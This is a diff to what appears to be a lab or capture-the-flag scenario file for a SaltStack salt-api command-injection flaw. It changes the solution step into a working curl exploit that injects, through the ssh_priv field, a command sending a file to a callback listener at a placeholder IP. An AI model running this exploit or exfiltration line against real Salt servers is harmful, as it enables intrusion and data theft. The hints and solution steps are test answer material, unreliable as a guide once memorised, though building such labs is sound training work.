@@ -36,18 +36,19 @@ vulns:
       medium:
         - "The /run endpoint accepts an ssh_priv value that reaches a shell."
       high:
-        - "Use the documented token/client/tgt/fun/roster fields and append the command to ssh_priv with a pipe."
+        - "Use the documented token/client/tgt/fun/roster fields and append a callback command to ssh_priv with a pipe; /run does not return command output."
     access_instructions:
       title: Exploit SaltStack and retrieve the injected artifact
       steps:
         - title: Execute the retrieval command
           instructions: |
-            From the participant, exploit https://{{NODE_IP}}:8000/run and retrieve the artifact with:
+            From the participant, start a one-shot HTTP listener on an address the lab node can reach, then set CALLBACK_IP to that address. Exploit https://{{NODE_IP}}:8000/run and retrieve the artifact by sending its contents to the listener:
             ```bash
+            CALLBACK_IP=YOUR_REACHABLE_IP
             curl -ksS 'https://{{NODE_IP}}:8000/run' \
               --data-urlencode 'token=12312' --data-urlencode 'client=ssh' \
               --data-urlencode 'tgt=*' --data-urlencode 'fun=a' \
               --data-urlencode 'roster=whip1ash' \
-              --data-urlencode 'ssh_priv=aaa|cat {{ARTIFACT_PATH}};'
+              --data-urlencode "ssh_priv=aaa|curl -fsS -m 8 --data-binary @{{ARTIFACT_PATH}} http://$CALLBACK_IP:18789/;"
             ```
-            Read the command output in the HTTP response and record the recovered value.
+            Read the captured POST body to recover the value. The Salt API response can be empty or time out after the command executes.
